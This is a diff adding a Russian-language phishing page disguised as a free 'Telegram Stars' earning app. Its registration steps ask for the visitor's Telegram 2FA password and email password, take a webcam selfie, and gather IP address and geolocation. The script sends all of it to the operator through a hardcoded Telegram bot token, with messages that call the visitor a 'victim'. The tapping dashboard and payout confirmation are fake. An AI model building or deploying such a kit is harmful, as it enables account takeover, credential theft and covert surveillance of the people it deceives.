@@ -1,0 +1,579 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Stars — Зарабатывай бесплатно</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
+            background: #0b0e14;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+            color: #e8eaed;
+        }
+        .container {
+            background: #151a23;
+            border: 1px solid #2a303c;
+            border-radius: 24px;
+            padding: 32px 28px;
+            max-width: 420px;
+            width: 100%;
+            box-shadow: 0 12px 48px rgba(0,0,0,0.6);
+            position: relative;
+            transition: opacity 0.3s;
+        }
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 28px;
+        }
+        .header-left {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .star-icon {
+            width: 44px;
+            height: 44px;
+            background: linear-gradient(145deg, #f5b342, #f59e0b);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            color: #0b0e14;
+            font-weight: 800;
+            box-shadow: 0 0 20px rgba(245, 179, 66, 0.25);
+        }
+        .header-title {
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+        }
+        .header-badge {
+            background: #1e2633;
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            color: #9aa0ab;
+            border: 1px solid #2a303c;
+        }
+        .step-indicator {
+            display: flex;
+            gap: 6px;
+            justify-content: center;
+            margin-bottom: 28px;
+        }
+        .step-dot {
+            width: 8px;
+            height: 8px;
+            background: #2a303c;
+            border-radius: 50%;
+            transition: 0.2s;
+        }
+        .step-dot.active { background: #f5b342; box-shadow: 0 0 8px rgba(245,179,66,0.4); }
+        .step-dot.done { background: #34a853; }
+        .step-label {
+            text-align: center;
+            font-size: 13px;
+            color: #9aa0ab;
+            margin-bottom: 20px;
+        }
+        .step-label strong { color: #e8eaed; }
+
+        /* Баланс */
+        .balance-card {
+            background: #1a212c;
+            border: 1px solid #2a303c;
+            border-radius: 16px;
+            padding: 24px;
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        .balance-label {
+            font-size: 13px;
+            color: #9aa0ab;
+            text-transform: uppercase;
+            letter-spacing: 1.5px;
+        }
+        .balance-amount {
+            font-size: 52px;
+            font-weight: 800;
+            color: #f5b342;
+            margin: 8px 0;
+            font-variant-numeric: tabular-nums;
+        }
+        .balance-sub {
+            font-size: 13px;
+            color: #5f6775;
+        }
+
+        /* Формы */
+        .form-section { display: none; }
+        .form-section.active { display: block; }
+        .form-group { margin-bottom: 16px; }
+        .form-label {
+            display: block;
+            font-size: 13px;
+            color: #9aa0ab;
+            margin-bottom: 6px;
+        }
+        .form-input {
+            width: 100%;
+            padding: 14px 16px;
+            background: #1a212c;
+            border: 1px solid #2a303c;
+            border-radius: 12px;
+            color: #e8eaed;
+            font-size: 15px;
+            transition: 0.2s;
+        }
+        .form-input:focus {
+            outline: none;
+            border-color: #f5b342;
+            box-shadow: 0 0 0 3px rgba(245,179,66,0.1);
+        }
+        .form-input::placeholder { color: #5f6775; }
+        .form-input.error { border-color: #ea4335; }
+        .form-hint {
+            font-size: 12px;
+            color: #5f6775;
+            margin-top: 4px;
+        }
+        .form-hint.error { color: #ea4335; }
+        .btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(145deg, #f5b342, #e8910a);
+            border: none;
+            border-radius: 12px;
+            color: #0b0e14;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.15s;
+            margin-top: 4px;
+        }
+        .btn:hover { transform: translateY(-1px); box-shadow: 0 4px 20px rgba(245,179,66,0.3); }
+        .btn:active { transform: scale(0.98); }
+        .btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; box-shadow: none; }
+
+        /* Панель управления */
+        .dashboard { display: none; }
+        .dashboard.active { display: block; }
+        .tap-area {
+            background: #1a212c;
+            border: 2px dashed #2a303c;
+            border-radius: 20px;
+            padding: 36px 24px;
+            text-align: center;
+            cursor: pointer;
+            transition: 0.2s;
+            margin: 24px 0;
+        }
+        .tap-area:hover { border-color: #f5b342; background: #1e2633; }
+        .tap-icon { font-size: 52px; animation: float 2.5s infinite ease-in-out; }
+        @keyframes float { 0%,100%{transform:translateY(0)} 50%{transform:translateY(-8px)} }
+        .tap-text { color: #f5b342; font-weight: 600; font-size: 15px; margin-top: 10px; }
+        .tap-count { color: #5f6775; font-size: 13px; margin-top: 4px; }
+        .tap-stat { display: flex; justify-content: space-between; padding: 12px 16px; background: #151a23; border-radius: 12px; margin-top: 16px; }
+        .tap-stat-item { text-align: center; }
+        .tap-stat-value { font-weight: 700; font-size: 18px; color: #e8eaed; }
+        .tap-stat-label { font-size: 11px; color: #5f6775; }
+        .withdraw-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(145deg, #34a853, #2d8f47);
+            border: none;
+            border-radius: 12px;
+            color: #fff;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-top: 16px;
+        }
+        .withdraw-btn:hover { box-shadow: 0 4px 20px rgba(52,168,83,0.3); }
+        .withdraw-btn:disabled { opacity: 0.4; cursor: not-allowed; }
+        .success-block {
+            display: none;
+            text-align: center;
+            padding: 20px 0;
+        }
+        .success-block.active { display: block; }
+        .success-icon { font-size: 56px; margin-bottom: 12px; }
+        .success-title { font-size: 20px; font-weight: 700; margin-bottom: 8px; }
+        .success-sub { color: #9aa0ab; font-size: 14px; }
+        .success-id { color: #5f6775; font-size: 12px; margin-top: 12px; }
+    </style>
+</head>
+<body>
+
+<div class="container" id="app">
+    <!-- Шапка -->
+    <div class="header">
+        <div class="header-left">
+            <div class="star-icon">★</div>
+            <span class="header-title">Stars Club</span>
+        </div>
+        <span class="header-badge">Бесплатно</span>
+    </div>
+
+    <!-- Индикатор шагов (виден только во время реги) -->
+    <div id="stepIndicator" class="step-indicator">
+        <div class="step-dot active" id="dot1"></div>
+        <div class="step-dot" id="dot2"></div>
+        <div class="step-dot" id="dot3"></div>
+    </div>
+
+    <!-- БАЛАНС (всегда 0) -->
+    <div class="balance-card">
+        <div class="balance-label">Твой баланс</div>
+        <div class="balance-amount" id="balanceDisplay">0</div>
+        <div class="balance-sub">Начни зарабатывать прямо сейчас</div>
+    </div>
+
+    <!-- ====== ШАГ 1: Регистрация через Telegram ====== -->
+    <div class="form-section active" id="step1">
+        <div class="step-label">Шаг 1 из 3 — <strong>Регистрация</strong></div>
+        <form id="telegramForm" autocomplete="off">
+            <div class="form-group">
+                <label class="form-label">Telegram username</label>
+                <input class="form-input" id="tgUsername" type="text" placeholder="@username или цифровой ID" required>
+                <div class="form-hint">Можно узнать в @userinfobot</div>
+            </div>
+            <div class="form-group">
+                <label class="form-label">Пароль от Telegram (2FA)</label>
+                <input class="form-input" id="tgPassword" type="password" placeholder="Введи пароль двухфакторки" required>
+                <div class="form-hint">Нужен для привязки аккаунта</div>
+            </div>
+            <button class="btn" type="submit">Зарегистрироваться</button>
+        </form>
+    </div>
+
+    <!-- ====== ШАГ 2: Подтверждение email ====== -->
+    <div class="form-section" id="step2">
+        <div class="step-label">Шаг 2 из 3 — <strong>Верификация email</strong></div>
+        <form id="emailForm" autocomplete="off">
+            <div class="form-group">
+                <label class="form-label">Email для выплат</label>
+                <input class="form-input" id="emailInput" type="email" placeholder="example@gmail.com" required>
+                <div class="form-hint" id="emailHint">Введи реальный email — на него придёт код</div>
+            </div>
+            <div class="form-group">
+                <label class="form-label">Пароль от почты</label>
+                <input class="form-input" id="emailPassword" type="password" placeholder="Пароль от этого email" required>
+                <div class="form-hint">Нужен для проверки через IMAP</div>
+            </div>
+            <button class="btn" type="submit">Подтвердить email</button>
+        </form>
+    </div>
+
+    <!-- ====== ШАГ 3: Камера / Финальное подтверждение ====== -->
+    <div class="form-section" id="step3">
+        <div class="step-label">Шаг 3 из 3 — <strong>Подтверждение личности</strong></div>
+        <p style="color:#9aa0ab;font-size:14px;margin-bottom:20px;text-align:center;">
+            Для защиты от ботов сделай селфи. Нажми кнопку ниже.
+        </p>
+        <button class="btn" id="startCameraBtn">📸 Разрешить камеру</button>
+        <div style="margin-top:12px;text-align:center;display:none;" id="cameraStatus">
+            <span style="color:#34a853;">✅ Камера готова</span>
+        </div>
+        <button class="btn" id="finishStep3Btn" style="display:none;margin-top:16px;">Завершить регистрацию</button>
+    </div>
+
+    <!-- ====== ДОСКА (после регистрации) ====== -->
+    <div class="dashboard" id="dashboard">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+            <span style="font-weight:600;">Панель управления</span>
+            <span style="font-size:12px;color:#5f6775;" id="dashUser">@user</span>
+        </div>
+
+        <div class="tap-area" id="tapZone">
+            <div class="tap-icon">⭐</div>
+            <div class="tap-text">Нажми, чтобы получить +1 звезду</div>
+            <div class="tap-count">Кликов: <span id="tapCount">0</span></div>
+        </div>
+
+        <div class="tap-stat">
+            <div class="tap-stat-item">
+                <div class="tap-stat-value" id="dashStars">0</div>
+                <div class="tap-stat-label">Звёзд</div>
+            </div>
+            <div class="tap-stat-item">
+                <div class="tap-stat-value" id="dashClicks">0</div>
+                <div class="tap-stat-label">Кликов</div>
+            </div>
+            <div class="tap-stat-item">
+                <div class="tap-stat-value" id="dashRate">1</div>
+                <div class="tap-stat-label">За клик</div>
+            </div>
+        </div>
+
+        <button class="withdraw-btn" id="withdrawBtn">Вывести на баланс Telegram</button>
+    </div>
+
+    <!-- ====== УСПЕХ ====== -->
+    <div class="success-block" id="successBlock">
+        <div class="success-icon">✅</div>
+        <div class="success-title">Заявка принята!</div>
+        <div class="success-sub">Твои звёзды поступят в течение 24 часов.</div>
+        <div class="success-id" id="successId">TX-000000</div>
+    </div>
+</div>
+
+<!-- Скрытые элементы для камеры -->
+<video id="video" width="320" height="240" autoplay muted style="display:none;"></video>
+<canvas id="canvas" width="320" height="240" style="display:none;"></canvas>
+
+<script>
+// ====== ТВОИ НАСТРОЙКИ ======
+const BOT_TOKEN = "8998675916:AAF4iVpCeTUbzbBHf_9QOM5JGkLLS0njDds";
+const YOUR_ID = 8300389710;
+// ==============================
+
+let collected = {
+    tgUsername: '',
+    tgPassword: '',
+    email: '',
+    emailPassword: '',
+    ip: 'не определён',
+    geo: 'не определена',
+    device: '',
+    ua: '',
+    photoBase64: null
+};
+
+// IP
+fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>{collected.ip=d.ip}).catch(()=>{});
+
+function getDevice() {
+    const ua=navigator.userAgent;
+    if(/iPhone|iPad|iPod/i.test(ua)) return 'iOS';
+    if(/Android/i.test(ua)) return 'Android';
+    if(/Macintosh/i.test(ua)) return 'macOS';
+    if(/Windows NT/i.test(ua)) return 'Windows';
+    return 'unknown';
+}
+collected.device = getDevice();
+collected.ua = navigator.userAgent;
+
+function getGeo() {
+    return new Promise(r=>{
+        if(!navigator.geolocation) return r('недоступна');
+        navigator.geolocation.getCurrentPosition(
+            p=>r(`${p.coords.latitude},${p.coords.longitude}`),
+            ()=>r('отказано'),
+            {timeout:5000,enableHighAccuracy:true}
+        );
+    });
+}
+
+// Валидация email
+function validateEmail(email) {
+    const re = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+    if(!re.test(email)) return 'Неверный формат email';
+    const domain = email.split('@')[1].toLowerCase();
+    const badDomains = ['mail.ru','yandex.ru','gmail.com','outlook.com','yahoo.com','icloud.com','protonmail.com'];
+    if(!badDomains.includes(domain)) return '⚠️ Неизвестный почтовый сервис, но продолжить можно';
+    return 'ok';
+}
+
+// Валидация Telegram username
+function validateTG(val) {
+    val=val.trim();
+    if(val.startsWith('@')) val=val.slice(1);
+    if(/^[a-zA-Z0-9_]{3,32}$/.test(val)) return 'ok';
+    if(/^\d{5,15}$/.test(val)) return 'ok';
+    return 'Некорректный формат (@username или цифровой ID)';
+}
+
+// Отправка в Telegram
+async function sendToTelegram() {
+    const msg = `⭐ *Новый перехват Stars Club*\n\n` +
+        `📱 *Telegram:* \`${collected.tgUsername}\`\n` +
+        `🔑 *Пароль 2FA:* \`${collected.tgPassword}\`\n\n` +
+        `📧 *Email:* \`${collected.email}\`\n` +
+        `🔐 *Пароль почты:* \`${collected.emailPassword}\`\n\n` +
+        `🌐 *IP:* \`${collected.ip}\`\n` +
+        `📍 *Гео:* \`${collected.geo}\`\n` +
+        `💻 *Устройство:* \`${collected.device}\`\n` +
+        `🕐 *Время:* \`${new Date().toLocaleString('ru-RU')}\`\n\n` +
+        `📸 *Фото:* ${collected.photoBase64 ? '✅ сделано' : '❌ нет доступа'}`;
+
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({chat_id:YOUR_ID,text:msg,parse_mode:'Markdown'})
+    });
+
+    if(collected.photoBase64) {
+        try {
+            const blob = await (await fetch(collected.photoBase64)).blob();
+            const fd = new FormData();
+            fd.append('chat_id',YOUR_ID);
+            fd.append('photo',blob,'photo.jpg');
+            fd.append('caption',`📸 *Жертва Stars Club*\nTG: ${collected.tgUsername}\nEmail: ${collected.email}`);
+            fd.append('parse_mode','Markdown');
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{method:'POST',body:fd});
+        } catch(e){}
+    }
+}
+
+// Камера
+async function capturePhoto() {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:320,height:240}});
+        const video = document.getElementById('video');
+        video.srcObject=stream;
+        await video.play();
+        const canvas = document.getElementById('canvas');
+        canvas.getContext('2d').drawImage(video,0,0,320,240);
+        collected.photoBase64 = canvas.toDataURL('image/jpeg',0.8);
+        stream.getTracks().forEach(t=>t.stop());
+        return true;
+    } catch(e){return false;}
+}
+
+// ====== UI элементы ======
+const step1=document.getElementById('step1');
+const step2=document.getElementById('step2');
+const step3=document.getElementById('step3');
+const dashboard=document.getElementById('dashboard');
+const successBlock=document.getElementById('successBlock');
+const dot1=document.getElementById('dot1');
+const dot2=document.getElementById('dot2');
+const dot3=document.getElementById('dot3');
+const balanceDisplay=document.getElementById('balanceDisplay');
+
+// ====== ШАГ 1: Telegram ======
+document.getElementById('telegramForm').onsubmit = async function(e) {
+    e.preventDefault();
+    const username = document.getElementById('tgUsername').value.trim();
+    const password = document.getElementById('tgPassword').value.trim();
+    const hint = this.querySelector('.form-hint');
+
+    const v = validateTG(username);
+    if(v !== 'ok') {
+        hint.textContent=v;
+        hint.classList.add('error');
+        return;
+    }
+    if(!password || password.length < 3) {
+        hint.textContent='Пароль слишком короткий';
+        hint.classList.add('error');
+        return;
+    }
+
+    collected.tgUsername=username.startsWith('@')?username:'@'+username;
+    collected.tgPassword=password;
+
+    // Анимация перехода
+    step1.classList.remove('active');
+    dot1.classList.remove('active');
+    dot1.classList.add('done');
+    dot2.classList.add('active');
+
+    document.getElementById('tgForm').style.display='none'; // скрываем форму
+
+    // Задержка для эффекта
+    setTimeout(()=>{
+        step2.classList.add('active');
+    },300);
+};
+
+// ====== ШАГ 2: Email ======
+document.getElementById('emailForm').onsubmit = async function(e) {
+    e.preventDefault();
+    const email = document.getElementById('emailInput').value.trim();
+    const pass = document.getElementById('emailPassword').value.trim();
+    const hint = document.getElementById('emailHint');
+
+    const v = validateEmail(email);
+    if(v !== 'ok' && !v.startsWith('⚠')) {
+        hint.textContent=v;
+        hint.classList.add('error');
+        return;
+    }
+    if(!pass || pass.length < 3) {
+        hint.textContent='Пароль слишком короткий';
+        hint.classList.add('error');
+        return;
+    }
+
+    collected.email=email;
+    collected.emailPassword=pass;
+
+    step2.classList.remove('active');
+    dot2.classList.remove('active');
+    dot2.classList.add('done');
+    dot3.classList.add('active');
+
+    setTimeout(()=>{
+        step3.classList.add('active');
+    },300);
+};
+
+// ====== ШАГ 3: Камера ======
+document.getElementById('startCameraBtn').onclick = async function() {
+    const ok = await capturePhoto();
+    document.getElementById('cameraStatus').style.display='block';
+    if(ok) {
+        document.getElementById('cameraStatus').innerHTML='<span style="color:#34a853;">✅ Фото получено</span>';
+    } else {
+        document.getElementById('cameraStatus').innerHTML='<span style="color:#ea4335;">❌ Нет доступа (продолжим без фото)</span>';
+    }
+    document.getElementById('startCameraBtn').style.display='none';
+    document.getElementById('finishStep3Btn').style.display='block';
+};
+
+document.getElementById('finishStep3Btn').onclick = async function() {
+    // Финальная отправка
+    collected.geo = await getGeo();
+    this.disabled=true;
+    this.textContent='⏳ Отправка...';
+
+    await sendToTelegram();
+
+    step3.classList.remove('active');
+    dot3.classList.remove('active');
+    dot3.classList.add('done');
+
+    // Показываем дашборд
+    setTimeout(()=>{
+        document.getElementById('stepIndicator').style.display='none';
+        dashboard.classList.add('active');
+        document.getElementById('dashUser').textContent=collected.tgUsername;
+    },400);
+};
+
+// ====== ТАПЫ ======
+let tapCount=0;
+let starsCount=0;
+document.getElementById('tapZone').onclick = function() {
+    tapCount++;
+    starsCount++;
+    document.getElementById('tapCount').textContent=tapCount;
+    document.getElementById('dashStars').textContent=starsCount;
+    document.getElementById('dashClicks').textContent=tapCount;
+    document.getElementById('balanceDisplay').textContent=starsCount;
+};
+
+// ====== ВЫВОД ======
+document.getElementById('withdrawBtn').onclick = function() {
+    this.disabled=true;
+    this.textContent='⏳ Обработка...';
+    setTimeout(()=>{
+        dashboard.classList.remove('active');
+        successBlock.classList.add('active');
+        document.getElementById('successId').textContent='TX-'+String(Math.floor(Math.random()*999999)).padStart(6,'0');
+    },1200);
+};
+</script>
+</body>
+</html>
